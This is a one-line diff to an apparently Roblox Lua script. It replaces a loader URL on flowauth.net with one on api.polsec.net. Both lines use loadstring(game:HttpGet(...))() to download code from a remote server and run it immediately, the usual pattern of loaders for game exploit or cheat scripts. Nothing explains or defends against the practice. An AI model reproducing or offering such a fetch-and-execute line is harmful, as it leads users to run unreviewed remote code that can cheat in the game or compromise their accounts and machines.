@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://flowauth.net/v1/loaders/5d197146bceda8a21cce667bf4a27cf7.lua"))()
+loadstring(game:HttpGet("https://api.polsec.net/loader/e8bfba09184aa65e/75dc4e168a78489d", true))()
